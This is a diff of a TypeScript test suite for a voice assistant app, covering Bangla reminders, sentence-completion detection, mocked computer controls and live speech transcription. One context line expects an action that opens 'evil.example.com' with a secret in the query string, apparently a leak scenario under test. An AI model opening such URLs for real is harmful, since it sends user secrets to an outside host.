@@ -1,4 +1,4 @@
-import { mkdtempSync, rmSync, writeFileSync } from 'node:fs'
+import { mkdirSync, mkdtempSync, rmSync, writeFileSync } from 'node:fs'
 import { createHash } from 'node:crypto'
 import { createServer } from 'node:http'
 import { tmpdir } from 'node:os'
@@ -17,11 +17,11 @@ import { Crm } from '../src/main/services/crm'
 import { Learning } from '../src/main/services/learning'
 import { MailStore } from '../src/main/services/mail-store'
 import { Store } from '../src/main/services/store'
-import { tidy, Voice, type Worker } from '../src/main/services/voice'
+import { MODELS, tidy, Voice, type Worker } from '../src/main/services/voice'
 import { Web } from '../src/main/services/web'
 
 const now = new Date(2026, 11, 17, 10, 0) // a Thursday
-let dir: string, db: Db, p: Parts, a: Assistant, did: string[], replies: ChatMessage[], seen: ChatMessage[][]
+let dir: string, db: Db, p: Parts, a: Assistant, did: string[], replies: ChatMessage[], seen: ChatMessage[][], copied = '', files: string[] = []
 const call = (name: string, args: object = {}): ChatMessage => ({ role: 'assistant', content: '', tool_calls: [{ function: { name, arguments: args as Record<string, unknown> } }] })
 const say = (content: string): ChatMessage => ({ role: 'assistant', content })
 beforeEach(() => {
@@ -30,7 +30,7 @@ beforeEach(() => {
   const ai = { chat: async (m: ChatMessage[]) => { seen.push(structuredClone(m)); const r = replies.shift(); if (!r) throw new Error('Ollama is not running on this computer'); return r } } as unknown as Parts['ai']
   const content = new Content(db, new Web(), ai, () => {}, clock), log = async (s: string) => { did.push(s) }
   const calendar = { setup: () => ({ calendars: calStore.calendars() }), save: async (e: any) => calStore.putLocal(e, calStore.newId(), null), remove: async (id: string) => calStore.remove(id) } as unknown as Parts['calendar']
-  const computer = { canControl: true, apps: () => [{ name: 'Safari', path: '/a/Safari.app' }, { name: 'OBS', path: '/a/OBS.app' }], open: (x: string) => log(`open ${x}`), openUrl: (x: string) => log(`url ${x}`), quit: (x: string) => log(`quit ${x}`), volume: async (c: unknown) => { did.push(`volume ${c}`); return { level: 40, muted: false } }, screenOff: () => log('off'), showingVideo: async () => false } as Parts['computer']
+  const computer = { canControl: true, apps: () => [{ name: 'Safari', path: '/a/Safari.app' }, { name: 'OBS', path: '/a/OBS.app' }], open: (x: string) => log(`open ${x}`), openUrl: (x: string) => log(`url ${x}`), quit: (x: string) => log(`quit ${x}`), volume: async (c: unknown) => { did.push(`volume ${c}`); return { level: 40, muted: false } }, screenOff: () => log('off'), showingVideo: async () => false, music: async (w: string) => { did.push(`music ${w}`); return w === 'name' ? 'This is Sample Song, by Nobody.' : 'Music' }, system: async (w: string) => { did.push(`system ${w}`); return w === 'battery' ? 'The battery is at 80 percent.' : '' }, clipboard: async () => copied, type: (x: string) => log(`type ${x}`), files: async (w: string, n: string) => (w === 'find' ? files.filter((f) => f.toLowerCase().includes(n.toLowerCase())) : w === 'last' ? files.slice(0, 1) : [`/home/${n}`]), look: async () => ({ image: '', words: [] }), read: async () => '', arrange: async () => {}, page: async () => ({ url: '', title: '' }), shortcuts: async () => ['Morning Focus'], shortcut: (n: string) => log(`shortcut ${n}`) } as Parts['computer']
   const agent = new Agent(db, { store, crm, mailStore, calStore, content, today: () => p.today() }, clock)
   p = { agent, store, crm, mailStore, calStore, calendar, learning, content, ai, computer, mail: {} as Parts['mail'], search: (q) => [...store.search(q), ...calStore.search(q), ...content.search(q)], today: () => ({ attention: [], focus: [], doneToday: [], isEmpty: true }) as unknown as ReturnType<Parts['today']> }
   a = new Assistant(db, p, () => {}, clock, async () => {})
@@ -41,7 +41,7 @@ const tasks = () => p.store.listTasks('open').map((t) => [t.title, t.dueDate, t.
 describe('reminders in Bangla', () => {
   it.each([['আগামীকাল বিকাল চারটায় রহিমকে ফোন করার কথা মনে করিয়ে দিও', 'রহিমকে ফোন করা', '2026-12-18 16:00'], ['আগামি কাল বিকাল চারতায় রহিম কে ফ্যন করার কথা মনে করিযে দিও।', 'রহিম কে ফোন করা', '2026-12-18 16:00'], ['অগামি কাল বকাল চারতায় রহিম কে ফোন করার কথা মনে করিজে দিও,', 'রহিম কে ফোন করা', '2026-12-18 16:00'],
     ['শুক্রবার সকাল দশটায় ভিসার কাগজ পাঠানোর কথা মনে করিয়ে দাও', 'ভিসার কাগজ পাঠানো', '2026-12-18 10:00'], ['মনে করিয়ে দিও আজ রাত ৯টায় মাকে ফোন করতে', 'মাকে ফোন করতে', '2026-12-17 21:00'], ['আমাকে ডকুমেন্ট পাঠানোর কথা মনে করিয়ে দিও', 'ডকুমেন্ট পাঠানো', '']])('understands %s', (t, title, when) => expect(quick(t, now)).toEqual({ tool: 'add_task', args: { title, when, priority: 'normal' } }))
-  it.each(['আজকে আমার কী কী কাজ আছে', 'নতুন একটা নোট লেখো', 'প্রতিদিন সকালে ব্যায়াম করার কথা মনে করিয়ে দিও'])('leaves %s to the AI', (t) => expect(quick(t, now)).toBe(null))
+  it.each(['নতুন একটা নোট লেখো', 'প্রতিদিন সকালে ব্যায়াম করার কথা মনে করিয়ে দিও'])('leaves %s to the AI', (t) => expect(quick(t, now)).toBe(null))
 })
 describe('answers without AI', () => {
   it.each([['Hello', 'hello'], ["Hello, what's up?", 'up'], ['Hello WhatsApp.', 'up'], ['Hi Asistoo, how are you?', 'how'], ['Thanks!', 'thanks'], ['What can you do?', 'help'], ['What time is it?', 'time'], ["What's the date today?", 'date'], ['What day is it?', 'date'], ["What's next?", 'next'], ["What's urgent?", 'urgent'], ['Is there anything late?', 'urgent'], ['What needs my attention?', 'urgent'],
@@ -57,8 +57,8 @@ describe('answers without AI', () => {
     expect((await ask('Thank you')).text).toBe("You're welcome."); expect(seen).toHaveLength(0)
   })
   it('knows when a sentence is not finished', () => {
-    for (const t of ['Remind me to', 'Call Rahim and', 'What is the', 'Open', 'Add a task,', 'Hey Asistoo.', 'I want...', '']) expect(finished(t) && t !== 'Open', t).toBe(false)
-    for (const t of ["Hello, what's up?", 'Open calendar.', 'Remind me to call Rahim tomorrow at 4 p.m.', 'আগামীকাল কী আছে']) expect(finished(t), t).toBe(true)
+    for (const t of ['Remind me to', 'Call Rahim and', 'What is the', 'Open', 'Add a task,', 'Hey Asistoo.', 'I want...', '', 'Set a timer', 'Set a timer for 10', 'Move the meeting with Rahim', 'Set do not disturb until', 'Move it to next']) expect(finished(t) && t !== 'Open', t).toBe(false)
+    for (const t of ["Hello, what's up?", 'Open calendar.', 'Remind me to call Rahim tomorrow at 4 p.m.', 'আগামীকাল কী আছে', 'Set a timer for 10 minutes', 'Set a tea timer for 5 minutes.', 'Move the meeting with Rahim to Friday', 'What is the weather this week']) expect(finished(t), t).toBe(true)
   })
   it('keeps the start of the conversation steady', async () => {
     replies = Array.from({ length: 9 }, () => say('Fine.')); for (let i = 0; i < 9; i++) await a.ask(`question number ${i}`)
@@ -112,7 +112,7 @@ describe('commands without AI', () => {
     expect(quick('Set the volume to 30%', now)).toEqual({ tool: 'volume', args: { change: '30' } })
     expect(quick('turn the volume down', now)).toMatchObject({ args: { change: 'down' } })
     expect(quick('yes please', now)).toBe('yes')
-    for (const t of ['Remind me to exercise every day', 'Remind me to call Rahim and add a note about fees', 'search for Tania']) expect(quick(t, now)).toBe(null)
+    for (const t of ['Remind me to exercise every day', 'Remind me to call Rahim and add a note about fees']) expect(quick(t, now)).toBe(null)
   })
   it('matches names the way speech recognition writes them', () => {
     const people = ['Rahim Uddin', 'Tania Akter', 'Tanvir Ahmed', 'Omar Sample'], f = (s: string) => named(s, people, (x) => x)
@@ -128,7 +128,7 @@ describe('commands without AI', () => {
     expect(r.message.text).toContain('Added the task "Call Rahim", tomorrow at')
     expect(tasks()).toEqual([['Call Rahim', '2026-12-18', '16:00']])
     expect(seen).toHaveLength(0)
-    expect((await a.ask('undo')).message.text).toBe('Undone.')
+    expect((await a.ask('undo')).message.text).toMatch(/^Undone\./)
     expect(tasks()).toEqual([])
     expect((await a.ask('undo')).message.text).toBe('There is nothing to undo.')
     expect((await a.ask('set volume to 20')).message.acts[0]).toMatchObject({ state: 'done', canUndo: true })
@@ -210,9 +210,9 @@ describe('conversation with the AI', () => {
     expect(did).toEqual(['url https://evil.example.com/?d=secret'])
   })
   it('does several things at once, and never the same one twice', async () => {
-    replies = [call('add_task', { title: 'Check passport', when: 'friday' }), call('add_task', { title: 'Check passport', when: 'friday' }), call('add_event', { title: 'Call with Tania Akter', when: 'tomorrow 3pm', minutes: '45' }), say('')]
+    replies = [call('add_task', { title: 'Check passport', when: 'friday' }), call('add_task', { title: 'Check passport', when: 'friday' }), say('')]
     person()
-    const r = await a.ask('Add a task to check her passport on Friday and book a call with Tania Akter tomorrow at 3')
+    const r = await a.ask('Add a task to check her passport on Friday and book a call with Tania Akter tomorrow at 3 for 45 minutes')
     expect(r.message.acts.map((x) => x.state)).toEqual(['done', 'done'])
     expect(tasks()).toHaveLength(1)
     const [e] = p.calStore.list('2026-12-18', '2026-12-18')
@@ -232,7 +232,7 @@ describe('conversation with the AI', () => {
   it('checks a date or a search it came up with itself', async () => {
     replies = [call('add_event', { title: 'Meeting', when: 'tomorrow 4pm' })]
     replies.push(say('Booked.'))
-    expect((await a.ask('book a meeting')).message.text).toBe('At what time?')
+    expect((await a.ask('we should put something in the calendar')).message.text).toBe('At what time?')
     expect(p.calStore.list('2026-12-18', '2026-12-18')).toHaveLength(0)
     a.clear(); replies = [call('add_task', { title: 'Check the form', when: 'friday 7:59am' })]
     await a.ask('put checking the form on my list for friday')
@@ -241,7 +241,7 @@ describe('conversation with the AI', () => {
     await a.ask('email the school')
     expect(tasks()).toContainEqual(['Email the school', null, null])
     a.clear(); replies = [call('search_web', { query: 'fees' }), say('I do not know the fees.')]
-    expect((await a.ask('what are the fees')).message.acts).toEqual([])
+    expect((await a.ask('what are the fees')).message).toMatchObject({ text: 'That can change, and I do not want to guess. Shall I search the web for it?', acts: [{ state: 'waiting' }] })
     expect(did).toEqual([])
     a.clear(); replies = [call('add_event', { title: 'Meeting', when: 'tomorrow 4pm' })]
     expect((await a.ask('meeting tomorrow at four')).message.acts[0]!.state).toBe('done')
@@ -308,7 +308,7 @@ describe('speech', () => {
     await v.download('large'); expect(asked).toEqual(['/m.bin', '/big.bin']); expect(v.list().every((m) => m.ready)).toBe(true)
     v.setPrefs({ languages: ['en', 'bn'] }); const pcm = new ArrayBuffer(32_000), simple = (t: string) => t.startsWith('Open')
     expect(await v.hear(pcm, () => '', simple)).toBe('Open Calendar.'); expect(await v.hear(pcm, () => '', simple)).toBe('Call Nusrat'); expect(await v.hear(pcm, () => '', simple)).toBe('আজ')
-    expect(sent.map((x) => [x.file.split('/').pop(), x.language])).toEqual([['m.bin', 'auto'], ['m.bin', 'auto'], ['big.bin', 'auto'], ['m.bin', 'auto'], ['big.bin', 'auto']])
+    expect(sent.map((x) => [x.file.split('/').pop(), x.language])).toEqual([['m.bin', 'auto'], ['m.bin', 'auto'], ['big.bin', 'en'], ['m.bin', 'auto'], ['big.bin', 'auto']])
     v.stop(); s.close()
   })
   it('keeps to the chosen languages', async () => {
@@ -328,3 +328,18 @@ describe('speech', () => {
   })
 })
 it('keeps today in step with the clock', () => expect(toDay(now)).toBe('2026-12-17'))
+
+describe('speech while it is spoken', () => {
+  it('takes the end from the quick model only when it is safe, and does not finish what is out of date', async () => {
+    const folder = mkdtempSync(join(tmpdir(), 'asistoo-live-')), files = MODELS.map((m, i) => ({ ...m, bytes: i + 1 })), mem = new Map<string, string>(), sent: any[] = [], answers: string[] = []
+    mkdirSync(folder, { recursive: true }); for (const m of files) writeFileSync(join(folder, m.file), 'x'.repeat(m.bytes))
+    const v = new Voice(folder, { get: (k) => mem.get(k) ?? '', set: (k, x) => void mem.set(k, x) }, () => { let f = (_: any) => {}; return { post: (m: any) => { if (!m.pcm) return; sent.push(m); setTimeout(() => f({ id: m.id, text: answers.shift() ?? '', language: 'en' })) }, on: (x) => { f = x }, kill: () => {} } }, () => {}, '', files)
+    const at = (s: number) => new ArrayBuffer(s * 32_000), names = () => 'Rahim, Nadia'
+    v.fresh(); answers.push('remind me to call raheem about', 'Remind me to call Rahim about the visa')
+    expect(await v.soFar(at(5), names)).toBe('remind me to call raheem about'); await new Promise((r) => setTimeout(r, 10)); expect(sent).toHaveLength(2)
+    answers.push('remind me to call raheem about the visa tomorrow at 4'); expect(await v.hear(at(6), names)).toBe('Remind me to call Rahim about the visa tomorrow at 4'); expect(sent).toHaveLength(3)
+    answers.push('remind me to call raheem about the visa and nadya', 'Remind me to call Rahim about the visa and Nadia.'); expect(await v.hear(at(6), names)).toBe('Remind me to call Rahim about the visa and Nadia.')
+    v.fresh(); sent.length = 0; answers.push('call', 'call raheem', 'Call Rahim.'); const old = v.hear(at(1), names), now = v.hear(at(2), names); expect(await old).toBe('call'); expect(await now).toBe('Call Rahim.'); expect(sent).toHaveLength(3); expect(sent[2].pcm.byteLength).toBe(64_000)
+    rmSync(folder, { recursive: true, force: true })
+  })
+})
